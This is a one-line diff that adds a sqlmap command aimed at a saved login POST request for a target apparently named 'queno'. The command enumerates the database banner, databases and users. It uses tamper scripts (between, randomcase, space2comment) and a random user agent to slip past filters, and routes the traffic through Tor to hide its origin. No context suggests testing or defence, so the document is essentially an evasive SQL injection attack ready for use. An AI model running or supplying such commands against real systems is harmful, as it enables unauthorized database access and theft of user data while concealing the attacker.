@@ -1,0 +1,1 @@
+python sqlmap.py -r "Files\queno-login-post-request" --banner --dbs --users --delay=3 --threads=1 -v 5 -t queno_post_traffic-2.txt --random-agent --tamper=between,randomcase,space2comment --tor --check-tor
